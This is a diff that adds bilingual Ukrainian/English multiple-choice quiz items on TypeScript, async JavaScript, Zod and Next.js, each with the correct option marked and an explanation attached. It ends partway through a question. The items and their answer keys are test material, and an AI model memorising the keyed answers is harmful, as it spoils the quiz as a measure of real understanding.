@@ -180,6 +180,158 @@ en: Why call `decoder.decode(chunk, { stream: true })` when reading a streaming 
 why.uk: Межі chunks не збігаються з межами символів. З `stream: true` декодер тримає незавершені байти до наступного chunk, інакше кирилиця чи emoji перетворюються на `�`. Межі SSE-подій теж треба збирати окремо в буфері.
 why.en: Chunk boundaries do not match character boundaries. With `stream: true` the decoder keeps incomplete bytes until the next chunk; otherwise Cyrillic or emoji turn into `�`. SSE event boundaries also have to be reassembled separately in a buffer.
 
+#### 7
+
+uk: Є функція `function isToolCall(p: Part): p is ToolCallPart { return p.type === 'tool-call' }`. Що дає тип повернення `p is ToolCallPart`?
+en: There is a function `function isToolCall(p: Part): p is ToolCallPart { return p.type === 'tool-call' }`. What does the `p is ToolCallPart` return type give you?
+
+- [ ] uk: TypeScript сам перевіряє в runtime, що `p` має всі поля `ToolCallPart`
+  en: TypeScript itself checks at runtime that `p` has every field of `ToolCallPart`
+- [ ] uk: Функція стає generic і приймає будь-який тип замість `Part`
+  en: The function becomes generic and accepts any type instead of `Part`
+- [x] uk: Після `if (isToolCall(p))` компілятор звужує тип `p` до `ToolCallPart`
+  en: After `if (isToolCall(p))` the compiler narrows `p` to `ToolCallPart`
+- [ ] uk: Це лише коментар для IDE, на перевірку типів він не впливає
+  en: It is only a hint for the IDE and does not affect type checking
+
+why.uk: Type predicate каже компілятору, як звужувати тип у гілці `if`. Але тіло функції пише людина: якщо перевірка неповна, компілятор повірить їй на слово.
+why.en: A type predicate tells the compiler how to narrow the type inside the `if` branch. The function body is still written by hand: if the check is incomplete, the compiler takes it on trust.
+
+#### 8
+
+uk: Конфіг моделей оголошено як `const models = { fast: 'claude-haiku', smart: 'claude-opus' } satisfies Record<string, string>`. Чим це краще за анотацію `const models: Record<string, string> = ...`?
+en: A model config is declared as `const models = { fast: 'claude-haiku', smart: 'claude-opus' } satisfies Record<string, string>`. How is this better than the annotation `const models: Record<string, string> = ...`?
+
+- [ ] uk: `satisfies` перевіряє значення в runtime, а анотація лише під час компіляції
+  en: `satisfies` checks the value at runtime, while the annotation checks only at compile time
+- [x] uk: Тип перевіряється, але виведений тип зберігає точні ключі `fast` і `smart`
+  en: The type is checked, but the inferred type keeps the exact keys `fast` and `smart`
+- [ ] uk: `satisfies` робить обʼєкт незмінним, як `Object.freeze`, і блокує запис у runtime
+  en: `satisfies` makes the object immutable, like `Object.freeze`, and blocks writes at runtime
+- [ ] uk: Різниці немає, `satisfies` — новіший синтаксис того самого
+  en: There is no difference; `satisfies` is newer syntax for the same thing
+
+why.uk: З анотацією тип змінної стає `Record<string, string>`, і `models.fsat` компілюється. З `satisfies` перевірка є, а виведений тип лишається вузьким, тож одрук у ключі дасть помилку.
+why.en: With the annotation the variable's type becomes `Record<string, string>`, and `models.fsat` compiles. With `satisfies` the check still happens, but the inferred type stays narrow, so a typo in a key is an error.
+
+#### 9
+
+uk: Схема відповіді моделі описана в Zod як `AnswerSchema`, а поруч вручну написано `interface Answer` з тими самими полями. Що краще?
+en: The model response schema is described in Zod as `AnswerSchema`, and next to it an `interface Answer` with the same fields is written by hand. What is better?
+
+- [ ] uk: Лишити обидва, бо Zod-схема не може бути джерелом TypeScript-типу
+  en: Keep both, because a Zod schema cannot be the source of a TypeScript type
+- [ ] uk: Прибрати схему й перевіряти дані через `instanceof Answer`
+  en: Remove the schema and check the data with `instanceof Answer`
+- [ ] uk: Генерувати Zod-схему з `interface` під час виконання програми
+  en: Generate the Zod schema from the `interface` while the program runs
+- [x] uk: Виводити тип через `type Answer = z.infer<typeof AnswerSchema>`
+  en: Derive the type with `type Answer = z.infer<typeof AnswerSchema>`
+
+why.uk: Тоді є одне джерело правди: змінили схему, і тип змінився разом з нею. `instanceof` не працює з interfaces, бо їх немає в runtime.
+why.en: Then there is a single source of truth: change the schema and the type changes with it. `instanceof` does not work with interfaces, since they do not exist at runtime.
+
+#### 10
+
+uk: Тип `Message` має поля `id`, `createdAt`, `role` і `content`. Функція створення приймає все, крім `id` і `createdAt`, які додає база. Як це описати без дублювання полів?
+en: The `Message` type has the fields `id`, `createdAt`, `role` and `content`. The create function takes everything except `id` and `createdAt`, which the database adds. How do you express this without duplicating fields?
+
+- [x] `Omit<Message, 'id' | 'createdAt'>`
+- [ ] uk: `Partial<Message>`, бо всі поля стануть необовʼязковими
+  en: `Partial<Message>`, because all fields become optional
+- [ ] uk: `Readonly<Message>`, бо `id` і `createdAt` не можна змінювати
+  en: `Readonly<Message>`, because `id` and `createdAt` must not change
+- [ ] uk: `Required<Message>` з подальшим видаленням полів у runtime
+  en: `Required<Message>` and then deleting the fields at runtime
+
+why.uk: `Omit` будує новий тип без указаних ключів і стежить за змінами `Message`. `Partial` зробив би необовʼязковими й `role` та `content`, тож порожній обʼєкт пройшов би перевірку.
+why.en: `Omit` builds a new type without the given keys and follows changes to `Message`. `Partial` would also make `role` and `content` optional, so an empty object would pass.
+
+#### 11
+
+uk: З увімкненим `strict` код `const last = messages.find(m => m.role === 'user'); console.log(last.content)` не компілюється. Чому?
+en: With `strict` enabled, the code `const last = messages.find(m => m.role === 'user'); console.log(last.content)` does not compile. Why?
+
+- [ ] uk: `find` у strict-режимі повертає `unknown`, і результат треба привести через `as Message`
+  en: In strict mode `find` returns `unknown`, and the result must be cast with `as Message`
+- [ ] uk: Стрілкові функції в `find` заборонені без явного типу параметра `m: Message`
+  en: Arrow functions in `find` are not allowed without an explicit parameter type `m: Message`
+- [x] uk: `find` повертає `Message | undefined`, а strict вимагає обробити `undefined`
+  en: `find` returns `Message | undefined`, and strict mode requires handling `undefined`
+- [ ] uk: `console.log` приймає лише рядки, а `content` може бути іншого типу, ніж `string`
+  en: `console.log` only takes strings, and `content` may be of a type other than `string`
+
+why.uk: Без `strictNullChecks` такий код компілюється й падає в runtime з `TypeError`, коли елемента немає. Strict-режим змушує явно обробити цей випадок.
+why.en: Without `strictNullChecks` this code compiles and fails at runtime with a `TypeError` when no element matches. Strict mode forces you to handle that case explicitly.
+
+#### 12
+
+uk: Користувач передав `temperature: 0`, а код робить `const t = options.temperature || 0.7`. Яке значення отримає `t`?
+en: A user passes `temperature: 0`, and the code does `const t = options.temperature || 0.7`. What value does `t` get?
+
+- [ ] uk: `0`, бо значення задане явно
+  en: `0`, because the value is set explicitly
+- [x] uk: `0.7`, бо `||` замінює й `0`; потрібен `??`
+  en: `0.7`, because `||` also replaces `0`; use `??`
+- [ ] uk: `undefined`, бо `0` не проходить перевірку типу
+  en: `undefined`, because `0` fails the type check
+- [ ] uk: Помилку компіляції через змішування `number` і `boolean`
+  en: A compile error from mixing `number` and `boolean`
+
+why.uk: `||` повертає праву частину для будь-якого falsy-значення: `0`, `''`, `false`. `??` спрацьовує лише на `null` і `undefined`, тож нуль збережеться.
+why.en: `||` returns the right side for any falsy value: `0`, `''`, `false`. `??` only kicks in for `null` and `undefined`, so zero is kept.
+
+#### 13
+
+uk: Запит до моделі запущено як `fetch(url, { signal: controller.signal })`, і користувач натиснув «Стоп», що викликає `controller.abort()`. Що станеться з promise від `fetch`?
+en: A model request was started as `fetch(url, { signal: controller.signal })`, and the user pressed "Stop", which calls `controller.abort()`. What happens to the promise from `fetch`?
+
+- [ ] uk: Він тихо завершиться з `undefined`, тож обробляти в коді нічого не треба
+  en: It quietly resolves with `undefined`, so there is nothing to handle
+- [ ] uk: Він продовжить чекати, доки сервер сам не закриє зʼєднання після генерації
+  en: It keeps waiting until the server closes the connection itself after generating
+- [ ] uk: Він завершиться успішно з частиною відповіді, отриманою до скасування
+  en: It resolves successfully with the part of the response received before the abort
+- [x] uk: Він відхилиться з `AbortError`, який варто відрізняти від справжньої помилки
+  en: It rejects with an `AbortError`, which you should tell apart from a real failure
+
+why.uk: Скасування — це rejection з `DOMException` на імʼя `AbortError`. Якщо його не відфільтрувати, UI покаже користувачу «помилку» на його ж натискання «Стоп».
+why.en: An abort is a rejection with a `DOMException` named `AbortError`. If you do not filter it out, the UI shows the user an "error" for their own press of "Stop".
+
+#### 14
+
+uk: Проєкт перевели на ES modules (`"type": "module"` у `package.json`), і рядок `path.join(__dirname, 'prompts')` падає з `ReferenceError`. Чому?
+en: A project was moved to ES modules (`"type": "module"` in `package.json`), and the line `path.join(__dirname, 'prompts')` fails with a `ReferenceError`. Why?
+
+- [ ] uk: У ES modules `__dirname` перейменовано на `__moduleDir` для сумісності з браузером
+  en: In ES modules `__dirname` was renamed to `__moduleDir` for browser compatibility
+- [x] uk: `__dirname` є лише в CommonJS; в ESM шлях беруть з `import.meta`
+  en: `__dirname` exists only in CommonJS; ESM gets the path from `import.meta`
+- [ ] uk: `path.join` в ESM працює лише з обʼєктами URL, а не зі звичайними рядками
+  en: In ESM `path.join` works only with URL objects, not with plain strings
+- [ ] uk: ES modules заборонено читати файли з диска без прапорця `--allow-fs-read`
+  en: ES modules may not read files from disk without the `--allow-fs-read` flag
+
+why.uk: `__dirname`, `__filename` і `require` — змінні обгортки CommonJS. В ESM їх немає, а шлях отримують через `import.meta.dirname` або `fileURLToPath(import.meta.url)`.
+why.en: `__dirname`, `__filename` and `require` are variables of the CommonJS wrapper. ESM does not have them, and the path comes from `import.meta.dirname` or `fileURLToPath(import.meta.url)`.
+
+#### 15
+
+uk: Треба отримати summary для 20 документів, і невдача одного не має скасовувати решту: потрібні всі успішні результати й список невдалих. Що використати?
+en: You need summaries for 20 documents, and a failure of one must not cancel the rest: you need all successful results and a list of the failed ones. What do you use?
+
+- [ ] uk: `Promise.all` з `try/catch` навколо нього й логуванням помилки
+  en: `Promise.all` wrapped in `try/catch` that logs the error
+- [ ] uk: `Promise.race`, бо він чекає на всі promises і збирає їхні результати
+  en: `Promise.race`, because it waits for every promise and collects the results
+- [x] uk: `Promise.allSettled` і розбір статусів кожного результату
+  en: `Promise.allSettled` and checking the status of each result
+- [ ] uk: `Promise.any`, бо він повертає всі успішні результати
+  en: `Promise.any`, because it returns every successful result
+
+why.uk: `allSettled` чекає на всі promises і повертає статус кожного. `Promise.all` у `try/catch` дасть лише першу помилку й жодного результату, а `Promise.any` поверне тільки перший успішний.
+why.en: `allSettled` waits for every promise and returns the status of each. `Promise.all` in a `try/catch` gives only the first error and no results, and `Promise.any` returns only the first success.
+
 ### Quiz: advanced
 
 #### 1
@@ -249,6 +401,108 @@ en: A client reads an SSE stream, splits each chunk on `\n\n` and parses each pa
 
 why.uk: Мережа ділить потік довільно, тож одна подія може прийти у двох chunks. Треба накопичувати текст у буфері, обробляти лише завершені події до `\n\n`, а хвіст лишати до наступного chunk.
 why.en: The network splits the stream arbitrarily, so one event can arrive in two chunks. Accumulate the text in a buffer, handle only complete events up to `\n\n`, and keep the tail for the next chunk.
+
+#### 5
+
+uk: Функція `async function ask() { try { return callModel() } catch (e) { return fallback() } }`. Коли `callModel()` відхиляється, fallback не викликається. Чому?
+en: A function `async function ask() { try { return callModel() } catch (e) { return fallback() } }`. When `callModel()` rejects, the fallback is not called. Why?
+
+- [ ] uk: `catch` в async-функціях ловить лише синхронні помилки й ніколи не ловить rejections
+  en: `catch` in async functions only catches synchronous errors and never catches rejections
+- [x] uk: Promise повертається без `await`, тож rejection стається вже поза `try`
+  en: The promise is returned without `await`, so the rejection happens outside the `try`
+- [ ] uk: `fallback()` теж async, і її результат губиться без `await`
+  en: `fallback()` is async too, and its result is lost without `await`
+- [ ] uk: TypeScript прибирає `try/catch` під час компіляції в ES2017
+  en: TypeScript strips the `try/catch` when compiling to ES2017
+
+why.uk: `return callModel()` віддає promise назовні, і функція виходить з `try` раніше, ніж він відхилиться. `return await callModel()` чекає результат усередині `try`, тож `catch` спрацює.
+why.en: `return callModel()` hands the promise out, and the function leaves the `try` before it rejects. `return await callModel()` waits for the result inside the `try`, so the `catch` runs.
+
+#### 6
+
+uk: `userId` і `conversationId` обидва мають тип `string`, і в коді їх двічі переплутали місцями у виклику `getConversation(userId, conversationId)`. Компілятор мовчав. Як захиститися на рівні типів?
+en: `userId` and `conversationId` both have the type `string`, and twice the code swapped them in a call to `getConversation(userId, conversationId)`. The compiler said nothing. How do you guard against this at the type level?
+
+- [ ] uk: Оголосити `type UserId = string`, бо кожен type alias створює окремий несумісний тип
+  en: Declare `type UserId = string`, because every type alias creates a distinct incompatible type
+- [ ] uk: Увімкнути `noImplicitAny`, і компілятор сам знайде переплутані аргументи однакового типу
+  en: Enable `noImplicitAny`, and the compiler will find swapped arguments of the same type
+- [x] uk: Branded type: `string & { readonly __brand: 'UserId' }`, що створюється після перевірки
+  en: A branded type: `string & { readonly __brand: 'UserId' }`, created after validation
+- [ ] uk: Замінити рядки на `number`, бо числові параметри TypeScript порівнює за позицією
+  en: Replace the strings with `number`, because TypeScript compares numeric parameters by position
+
+why.uk: Через structural typing alias лише дає нове імʼя, і два рядки сумісні. Brand додає фіктивне поле, тож `UserId` і `ConversationId` стають несумісними, а в runtime це звичайний рядок.
+why.en: Because of structural typing an alias only adds a name, and two strings stay compatible. A brand adds a phantom field, so `UserId` and `ConversationId` become incompatible, while at runtime it is a plain string.
+
+#### 7
+
+uk: Аргументи tool від моделі перевіряються схемою `z.object({ query: z.string(), filters: FiltersSchema.optional() })`. Модель іноді пише `filter` замість `filters`: перевірка проходить, а фільтри тихо губляться. Що змінити?
+en: Tool arguments from the model are checked with the schema `z.object({ query: z.string(), filters: FiltersSchema.optional() })`. The model sometimes writes `filter` instead of `filters`: validation passes, and the filters are silently lost. What do you change?
+
+- [ ] uk: Перейти з `safeParse` на `parse`, бо `safeParse` не перевіряє optional-поля
+  en: Switch from `safeParse` to `parse`, because `safeParse` skips optional fields
+- [ ] uk: Взяти `z.looseObject`, щоб зберегти невідомі ключі й читати `filter` як запасний варіант
+  en: Use `z.looseObject` to keep unknown keys and read `filter` as a fallback
+- [x] uk: `z.object` мовчки відкидає невідомі ключі; `z.strictObject` зробить одрук помилкою
+  en: `z.object` silently strips unknown keys; `z.strictObject` makes the typo an error
+- [ ] uk: Задати `filters` як `z.any()`, щоб Zod приймав будь-яку назву цього поля
+  en: Declare `filters` as `z.any()` so Zod accepts any name for this field
+
+why.uk: За замовчуванням `z.object` прибирає невідомі ключі з результату, тож одрук не дає помилки. `z.strictObject` (або `.strict()`) відхиляє зайві ключі, і помилку можна повернути моделі; запасне читання `filter` лише ховає проблему до наступного одруку.
+why.en: By default `z.object` strips unknown keys from the result, so a typo raises no error. `z.strictObject` (or `.strict()`) rejects extra keys, and the error can go back to the model; reading `filter` as a fallback only hides the problem until the next typo.
+
+#### 8
+
+uk: Виклик моделі має зупинятися або на «Стоп» (через `controller`), або через 30 с. Зараз код робить `setTimeout(() => controller.abort(), 30_000)`, і UI в обох випадках показує «Зупинено вами». Як краще?
+en: A model call must stop either on "Stop" (through `controller`) or after 30 s. Now the code does `setTimeout(() => controller.abort(), 30_000)`, and the UI shows "Stopped by you" in both cases. What is better?
+
+- [ ] uk: Передати масив `signal: [controller.signal, timeoutSignal]`, і `fetch` сам їх обʼєднає
+  en: Pass an array `signal: [controller.signal, timeoutSignal]`, and `fetch` merges them itself
+- [ ] uk: Обгорнути `fetch` у `Promise.race` з таймером, бо так запит теж зупиниться через 30 с
+  en: Wrap `fetch` in `Promise.race` with a timer, since the request then also stops after 30 s
+- [ ] uk: Прибрати таймер, бо `fetch` у Node.js сам відхиляється з `TimeoutError` через 30 с
+  en: Drop the timer, since `fetch` in Node.js rejects with a `TimeoutError` after 30 s by itself
+- [x] uk: `AbortSignal.any([controller.signal, AbortSignal.timeout(30_000)])` і перевірка `error.name`
+  en: `AbortSignal.any([controller.signal, AbortSignal.timeout(30_000)])` and a check of `error.name`
+
+why.uk: `AbortSignal.timeout` скасовує з `TimeoutError`, а `controller.abort()` — з `AbortError`, і `AbortSignal.any` передає причину того signal, що спрацював першим. `Promise.race` лише перестає чекати, а запит працює далі й витрачає токени.
+why.en: `AbortSignal.timeout` aborts with a `TimeoutError`, while `controller.abort()` aborts with an `AbortError`, and `AbortSignal.any` carries the reason of whichever signal fires first. `Promise.race` only stops waiting, while the request keeps running and spending tokens.
+
+#### 9
+
+uk: У клієнті є `async function callTool<T>(name: string): Promise<T> { return (await fetch(...)).json() }`, і всі пишуть `callTool<SearchResult>('search')`. У чому проблема такого generic?
+en: A client has `async function callTool<T>(name: string): Promise<T> { return (await fetch(...)).json() }`, and everyone writes `callTool<SearchResult>('search')`. What is the problem with this generic?
+
+- [ ] uk: Generic-функції не можуть бути async, тож `T` губиться після `await`
+  en: Generic functions cannot be async, so `T` is lost after the `await`
+- [x] uk: `T` є лише в типі результату, тож це прихований `as` без перевірки
+  en: `T` is only in the return type, so it is a hidden `as` with no check
+- [ ] uk: Явний аргумент типу помітно сповільнює компіляцію на великих проєктах
+  en: An explicit type argument noticeably slows down compilation on large projects
+- [ ] uk: `json()` повертає `string`, тож `T` завжди буде рядком
+  en: `json()` returns a `string`, so `T` will always be a string
+
+why.uk: Компілятор не може вивести чи перевірити `T`, він просто вірить викликачу. Краще приймати Zod-схему параметром і виводити тип з неї, тоді тип і перевірка збігаються.
+why.en: The compiler cannot infer or check `T`; it simply trusts the caller. Better to take a Zod schema as a parameter and infer the type from it, so the type and the check match.
+
+#### 10
+
+uk: Batch-скрипт робить `await Promise.all(docs.map(d => embed(d)))` для 5 000 документів. Провайдер починає повертати 429, а процесу бракує памʼяті. Що змінити?
+en: A batch script does `await Promise.all(docs.map(d => embed(d)))` for 5,000 documents. The provider starts returning 429, and the process runs short of memory. What do you change?
+
+- [ ] uk: Замінити `Promise.all` на `Promise.allSettled`, і помилки 429 від провайдера зникнуть
+  en: Replace `Promise.all` with `Promise.allSettled`, and the 429 errors from the provider go away
+- [ ] uk: Обробляти документи строго по одному через `for...of` з `await` на кожному
+  en: Process the documents strictly one at a time with `for...of` and an `await` on each
+- [ ] uk: Перенести виклики у `worker_threads`, щоб кожен запит мав окремий потік
+  en: Move the calls into `worker_threads` so each request gets its own thread
+- [x] uk: Обмежити паралельність пулом (напр. `p-limit`) і додати backoff на 429
+  en: Cap concurrency with a pool (e.g. `p-limit`) and add backoff on 429
+
+why.uk: `map` одразу запускає всі 5 000 запитів, і їх не стримує жоден ліміт. Пул тримає кілька запитів у польоті, а `allSettled` чи окремі потоки кількість одночасних запитів не зменшують.
+why.en: `map` starts all 5,000 requests at once with nothing holding them back. A pool keeps a few requests in flight, while `allSettled` or extra threads do not reduce the number of concurrent requests.
 
 ## Skill: nextjs
 
@@ -413,6 +667,142 @@ en: A message list is rendered with `messages.map(...)`, and items can be added 
 why.uk: React за `key` розуміє, який елемент є тим самим між рендерами, і зберігає його стан. З індексом після вставки на початок стан (наприклад, введений текст) переїде до іншого елемента, а випадковий ключ щоразу перестворює всі елементи.
 why.en: React uses `key` to tell which element is the same between renders and preserves its state. With an index, after an insertion at the start the state (for example, typed text) moves to a different element, and a random key recreates every element on each render.
 
+#### 8
+
+uk: Ви додали `app/chat/error.tsx` як звичайний компонент без директив, і збірка вимагає змін. Що не так?
+en: You added `app/chat/error.tsx` as a plain component without directives, and the build asks for changes. What is wrong?
+
+- [ ] uk: `error.tsx` має бути async Server Component, щоб читати помилку з бази
+  en: `error.tsx` must be an async Server Component so it can read the error from the database
+- [ ] uk: `error.tsx` дозволено лише в корені `app/`, а не в сегментах
+  en: `error.tsx` is allowed only at the root of `app/`, not in segments
+- [x] uk: `error.tsx` має бути Client Component з директивою `'use client'`
+  en: `error.tsx` must be a Client Component with the `'use client'` directive
+- [ ] uk: `error.tsx` має експортувати функцію `GET`, як Route Handler
+  en: `error.tsx` must export a `GET` function, like a Route Handler
+
+why.uk: Error boundary в React працює на клієнті й отримує функцію для повторної спроби, тож `error.tsx` завжди Client Component.
+why.en: A React error boundary works on the client and receives a function for retrying, so `error.tsx` is always a Client Component.
+
+#### 9
+
+uk: Client Component `ChatShell` (з `'use client'`) імпортує й рендерить Server Component `ConversationList`, що читає з бази. Що станеться і як правильно?
+en: A Client Component `ChatShell` (with `'use client'`) imports and renders a Server Component `ConversationList` that reads from the database. What happens, and what is right?
+
+- [ ] uk: Усе працює: Next.js сам виконає імпортований компонент на сервері, а не в браузері
+  en: Everything works: Next.js runs the imported component on the server, not in the browser
+- [x] uk: Імпорт робить його клієнтським; передайте його в `ChatShell` через `children`
+  en: The import makes it a client component; pass it to `ChatShell` as `children`
+- [ ] uk: Треба додати `'use server'` на початок файлу `ConversationList`, і він лишиться серверним
+  en: Add `'use server'` at the top of the `ConversationList` file, and it stays on the server
+- [ ] uk: Треба обгорнути `ConversationList` у `Suspense` всередині `ChatShell`
+  en: Wrap `ConversationList` in `Suspense` inside `ChatShell`
+
+why.uk: Усе, що імпортує файл з `'use client'`, потрапляє в клієнтський bundle. Якщо Server Component рендерить батько-сервер і передає як `children`, він лишається на сервері. `'use server'` позначає Server Functions, а не компоненти.
+why.en: Everything a `'use client'` file imports goes into the client bundle. If a server parent renders the Server Component and passes it as `children`, it stays on the server. `'use server'` marks Server Functions, not components.
+
+#### 10
+
+uk: Файл `lib/llm.ts` читає `process.env.ANTHROPIC_API_KEY` і починається з `import 'server-only'`. Що станеться, якщо Client Component імпортує цей файл?
+en: The file `lib/llm.ts` reads `process.env.ANTHROPIC_API_KEY` and starts with `import 'server-only'`. What happens if a Client Component imports this file?
+
+- [ ] uk: Ключ потрапить у bundle, але Next.js його зашифрує
+  en: The key goes into the bundle, but Next.js encrypts it first
+- [ ] uk: Модуль завантажиться, але `process.env` у браузері буде порожнім
+  en: The module loads, but `process.env` is simply empty in the browser
+- [ ] uk: Next.js автоматично перетворить виклики модуля на Server Actions
+  en: Next.js automatically turns the module's calls into Server Actions
+- [x] uk: Збірка впаде з помилкою, і модуль не потрапить на клієнт
+  en: The build fails with an error, and the module never reaches the client
+
+why.uk: `server-only` перетворює випадковий імпорт серверного коду на помилку збірки. Без нього змінна без `NEXT_PUBLIC_` у браузері була б `undefined`, а помилка проявилася б лише в runtime.
+why.en: `server-only` turns an accidental import of server code into a build error. Without it a variable lacking `NEXT_PUBLIC_` would be `undefined` in the browser, and the problem would only show up at runtime.
+
+#### 11
+
+uk: Docker-образ зібрали один раз з `NEXT_PUBLIC_API_URL=https://staging.example.com`, а в production запустили з іншим значенням цієї змінної. Що побачить браузер?
+en: A Docker image was built once with `NEXT_PUBLIC_API_URL=https://staging.example.com`, and in production it runs with a different value of that variable. What does the browser see?
+
+- [x] uk: Staging-адресу, бо значення вбудовано в JavaScript під час `next build`
+  en: The staging address, because `next build` inlined the value into the JavaScript
+- [ ] uk: Production-адресу, бо Next.js читає змінні під час старту контейнера
+  en: The production address, because Next.js reads variables when the container starts
+- [ ] uk: `undefined`, бо змінні з префіксом доступні лише під час збірки
+  en: `undefined`, because prefixed variables are available only during the build
+- [ ] uk: Помилку старту, бо значення змінної не збігається з тим, що було під час збірки
+  en: A startup error, because the value does not match the one used at build time
+
+why.uk: `next build` замінює `process.env.NEXT_PUBLIC_*` на рядки в клієнтському коді. Щоб один образ працював у різних середовищах, публічні значення віддають з сервера в runtime.
+why.en: `next build` replaces `process.env.NEXT_PUBLIC_*` with literal strings in client code. For one image to work across environments, public values are served from the server at runtime.
+
+#### 12
+
+uk: Server Action створює розмову в базі, але сторінка `/chats` після цього показує старий список. Чого бракує?
+en: A Server Action creates a conversation in the database, but the `/chats` page still shows the old list afterwards. What is missing?
+
+- [ ] uk: Директиви `'use client'` у файлі з Server Action
+  en: A `'use client'` directive in the Server Action's file
+- [ ] uk: Виклику `router.push('/chats')` на сервері всередині дії
+  en: A call to `router.push('/chats')` on the server inside the action
+- [x] uk: Інвалідації кешу в дії, напр. `revalidatePath('/chats')`
+  en: Cache invalidation in the action, e.g. `revalidatePath('/chats')`
+- [ ] uk: Повернення всього списку розмов як результату дії
+  en: Returning the whole conversation list as the action result
+
+why.uk: Після зміни даних треба сказати Next.js, які закешовані дані застаріли. `revalidatePath` чи `updateTag` у дії оновлюють кеш, і відповідь дії одразу несе новий UI.
+why.en: After changing data you have to tell Next.js which cached data is stale. `revalidatePath` or `updateTag` in the action refresh the cache, and the action's response carries the new UI right away.
+
+#### 13
+
+uk: Компонент отримує prop `messages` і має `useEffect(() => setCount(messages.length), [messages])`, щоб показати кількість. Що краще?
+en: A component receives a `messages` prop and has `useEffect(() => setCount(messages.length), [messages])` to show the count. What is better?
+
+- [ ] uk: Додати `count` у масив залежностей, щоб ефект був повним
+  en: Add `count` to the dependency array so the effect is complete
+- [ ] uk: Замінити `useEffect` на `useLayoutEffect`, щоб не було мерехтіння
+  en: Replace `useEffect` with `useLayoutEffect` to avoid flicker
+- [ ] uk: Зберігати `messages` у `useRef`, щоб уникнути повторного рендеру
+  en: Store `messages` in `useRef` to avoid a re-render
+- [x] uk: Обчислювати під час рендеру: `const count = messages.length`
+  en: Compute it during render: `const count = messages.length`
+
+why.uk: Похідне значення не потребує окремого стану. Ефект дає зайвий рендер зі старим значенням, а потім ще один з новим.
+why.en: A derived value does not need its own state. The effect causes an extra render with the stale value and then another with the new one.
+
+#### 14
+
+uk: У полі вводу написано `<input value={text} />` без `onChange`. Що побачить користувач?
+en: An input is written as `<input value={text} />` without `onChange`. What does the user see?
+
+- [ ] uk: Поле працює, а стан `text` оновлюється автоматично
+  en: The field works, and the `text` state updates automatically
+- [x] uk: Поле не реагує на введення, бо `value` фіксує React
+  en: The field ignores typing, because React pins its `value`
+- [ ] uk: Поле стає некерованим і саме зберігає введене
+  en: The field becomes uncontrolled and keeps the input itself
+- [ ] uk: Поле очищується після кожного натиску клавіші
+  en: The field clears after every key press
+
+why.uk: Controlled input показує лише значення зі стану. Без `onChange`, що викликає `setText`, стан не змінюється, тож введене одразу відкочується, а React попереджає в консолі.
+why.en: A controlled input shows only the value from state. Without an `onChange` that calls `setText`, the state never changes, so typing is rolled back at once, and React warns in the console.
+
+#### 15
+
+uk: Сторінка `app/chats/[id]/page.tsx` у сучасному Next.js читає `params.id` напряму й отримує не те, що очікувалося. Як правильно?
+en: The page `app/chats/[id]/page.tsx` in current Next.js reads `params.id` directly and does not get what it expects. What is right?
+
+- [ ] uk: Читати `id` з `window.location`, бо `params` доступні лише на клієнті
+  en: Read `id` from `window.location`, because `params` are only available on the client
+- [ ] uk: Перейменувати папку на `[[id]]`, щоб `params` став синхронним
+  en: Rename the folder to `[[id]]` so `params` becomes synchronous
+- [x] uk: `params` — це Promise, тож потрібно `const { id } = await params`
+  en: `params` is a Promise, so you need `const { id } = await params`
+- [ ] uk: Додати `export const dynamic = 'force-static'`, щоб `params` заповнився
+  en: Add `export const dynamic = 'force-static'` so `params` gets filled
+
+why.uk: Починаючи з Next.js 15 `params` і `searchParams` передаються як Promise, а з 16 синхронний доступ прибрано. Їх читають через `await` у Server Component або `use()` у Client Component.
+why.en: Since Next.js 15 `params` and `searchParams` are passed as a Promise, and Next.js 16 removed synchronous access. You read them with `await` in a Server Component or `use()` in a Client Component.
+
 ### Quiz: advanced
 
 #### 1
@@ -482,6 +872,108 @@ en: A Server Component makes three sequential `await`s: the profile, conversatio
 
 why.uk: Послідовні `await` створюють waterfall: час складається. `Promise.all` запускає незалежні запити разом, а окремі Suspense boundaries дають показати швидкі частини сторінки, не чекаючи повільних.
 why.en: Sequential `await`s create a waterfall: the times add up. `Promise.all` starts independent queries together, and separate Suspense boundaries let fast parts of the page show without waiting for slow ones.
+
+#### 5
+
+uk: Чат на клієнті викликає Server Action, що повертає відповідь моделі, і паралельно через `Promise.all` ще дві дії для підказок. Підказки зʼявляються лише після відповіді. Чому, і що краще?
+en: A chat on the client calls a Server Action that returns the model response, and in parallel two more actions for suggestions via `Promise.all`. The suggestions show up only after the response. Why, and what is better?
+
+- [ ] uk: Сервер ставить Server Actions у глобальну чергу; треба збільшити кількість воркерів
+  en: The server puts Server Actions in a global queue; increase the number of server workers
+- [ ] uk: `Promise.all` не працює з Server Actions; треба викликати їх через `setTimeout`
+  en: `Promise.all` does not work with Server Actions; call them through `setTimeout`
+- [x] uk: Клієнт відправляє дії по одній; читання й стрімінг краще робити через Route Handler
+  en: The client sends actions one at a time; use a Route Handler for reads and streaming
+- [ ] uk: Server Actions кешуються, тож друга й третя чекають на кеш першої
+  en: Server Actions are cached, so the second and third wait for the first one's cache
+
+why.uk: Next.js на клієнті відправляє Server Actions послідовно, щоб UI відповідав результату кожної дії. Server Actions призначені для змін, а для паралельних читань і стрімінгу є Route Handlers.
+why.en: Next.js dispatches Server Actions sequentially on the client so the UI matches each action's result. Server Actions are meant for mutations; Route Handlers are for parallel reads and streaming.
+
+#### 6
+
+uk: Після перейменування розмови Server Action викликає `revalidateTag('conversations', 'max')`, і користувач ще якийсь час бачить стару назву. Що змінити?
+en: After a conversation is renamed, the Server Action calls `revalidateTag('conversations', 'max')`, and the user still sees the old name for a while. What do you change?
+
+- [x] uk: Викликати `updateTag('conversations')`, щоб тег застарів одразу
+  en: Call `updateTag('conversations')` so the tag expires immediately
+- [ ] uk: Повторити `revalidateTag` у `setTimeout` через кілька секунд після дії
+  en: Repeat `revalidateTag` in a `setTimeout` a few seconds after the action
+- [ ] uk: Перенести інвалідацію в proxy, бо він виконується перед кожним запитом
+  en: Move the invalidation into the proxy, since it runs before every request
+- [ ] uk: Вимкнути кеш для всього застосунку в `next.config` і читати базу щоразу
+  en: Disable caching for the whole app in `next.config` and hit the database every time
+
+why.uk: `revalidateTag` з профілем `'max'` працює як stale-while-revalidate: віддає старе й оновлює у фоні. `updateTag` створений для read-your-own-writes і доступний лише в Server Actions.
+why.en: `revalidateTag` with the `'max'` profile works as stale-while-revalidate: it serves stale data and refreshes in the background. `updateTag` is built for read-your-own-writes and is available only in Server Actions.
+
+#### 7
+
+uk: У Server Component оголошено inline Server Action, що використовує змінну `apiKey`, прочитану в тілі компонента. Чим це ризиковано?
